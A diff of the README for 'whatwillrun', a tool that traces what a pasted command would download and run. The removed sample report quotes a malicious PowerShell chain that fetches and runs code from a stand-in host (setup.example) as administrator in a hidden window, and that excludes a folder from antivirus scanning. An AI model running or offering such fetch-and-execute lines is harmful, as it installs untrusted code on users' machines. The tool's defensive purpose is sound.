@@ -70,51 +70,7 @@ What to do
 
 With a command that you do not trust, type `whatwillrun` alone and paste the command when it asks. Nothing in it can reach your terminal that way. If you forget the quotes, your terminal runs what comes after the `|`.
 
-<details>
-<summary>What a STOP looks like: the whole answer to the command in the animation</summary>
-
-```text
-STOP. Do not run this.
-
-What will run
-   1. your command
-   2.   ps (PowerShell script)                 824 B
-        https://setup.example/ps
-   3.     PowerShell script hidden inside      185 B
-   4.       update.ps1 (PowerShell script)     as administrator, in a hidden window, 848 B
-            https://setup.example/encrypted/update.ps1
-   5.         PowerShell script hidden inside  522 B
-   6.           7za.exe (program)              102 B, unknown to VirusTotal
-                https://setup.example/encrypted/7za.exe
-   7.           1.exe (program)                214 B, unknown to VirusTotal, in 1.zip
-                https://setup.example/encrypted/1.zip
-
-Why
-  - contains encrypted code, with its key, that is decrypted and run (step 2, line 1)
-      Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList '-NoProfile', '-Command', 'irm -Uri "https://setup.example/encrypted/update.ps1" -UserAg…
-  - tells the antivirus to ignore a folder, then runs a program from it (step 5, line 8)
-      C:\Users\user\AppData\Local\Temp\svc_<?>\7za.exe
-  - runs in a hidden window (step 3, line 1)
-      irm -Uri "https://setup.example/encrypted/update.ps1" -UserAgent "ai powershell" | iex
-  - opens an archive whose password is written in the script, which blinds the antivirus (step 5, line 8)
-      https://setup.example/encrypted/1.zip (1)
-
-Good to know
-  - asks for administrator rights (step 3, line 1)
-      irm -Uri "https://setup.example/encrypted/update.ps1" -UserAgent "ai powershell" | iex
-
-Where it comes from
-  - setup.example
-
-Not checked
-  - 6. 7za.exe: I neither opened nor ran it, and nobody vouches for it: https://www.virustotal.com/gui/file/49b33cab77937532fd45e7ad1f43b30522bd249b12bd7206c0f6377416ba4dbe
-  - 7. 1.exe: the archive is protected or of a kind that I do not open
-
-What to do
-  Close the page that gave you this. Already ran it? Type: whatwillrun --infected
-```
-
-</details>
+A STOP looks like [the whole answer to the command in the animation](docs/answer.md).
 
 It also takes an address, a GitHub project or a file:
 
@@ -152,6 +108,8 @@ Antivirus engines often report honest tools. `--deep` checks whether the big eng
 ```sh
 whatwillrun --deep SpecterOps/SharpHound
 ```
+
+This needs a [key for VirusTotal](#optional-keys): without its answer, a STOP stays a STOP.
 
 If all of this explains the alarm, STOP becomes CHECK FIRST, with the explanation. It never becomes NOTHING FOUND. What is written in a script, such as an antivirus turned off or passwords stolen, is never excused, whoever wrote it. Neither a valid signature nor a sandbox that says "harmless" counts in its favour, because I measured that malware has them too.
 
@@ -246,7 +204,16 @@ The repository is also a plugin. It tells Claude to check a command before sugge
 
 ## Related projects
 
-I looked for a tool that took any command and followed it to the end, and did not find one. These do neighbouring jobs:
+Other tools protect you from the same commands:
+
+- [tirith](https://github.com/sheeki03/tirith) sits in your terminal and blocks a dangerous command when you type or paste it.
+- [vet](https://github.com/vet-run/vet) shows what changed in a script since the last time, runs a linter on it, then asks before running it.
+- [soothsay](https://github.com/rijuld/soothsay) says in plain English what a shell script would do, follows the scripts that it downloads, up to three levels, and can stop an agent.
+- [safe](https://github.com/forloopcodes/safe) gives an installer a risk score from its code, known vulnerabilities and the reputation of its site.
+
+I wrote whatwillrun because I wanted PowerShell as well as shell, encrypted scripts opened, the chain followed down to the programs, and the mistakes published with the results. Unlike vet, soothsay and safe, it never runs the command for you, even after a check.
+
+These look at something else:
 
 - [GuardDog](https://github.com/DataDog/guarddog) looks inside PyPI and npm packages.
 - [SkillSpector](https://github.com/NVIDIA/SkillSpector), [agent-scan](https://github.com/snyk/agent-scan), [skill-scanner](https://github.com/cisco-ai-defense/skill-scanner) and [repo-forensics](https://github.com/alexgreensh/repo-forensics) read agent skills and MCP servers.
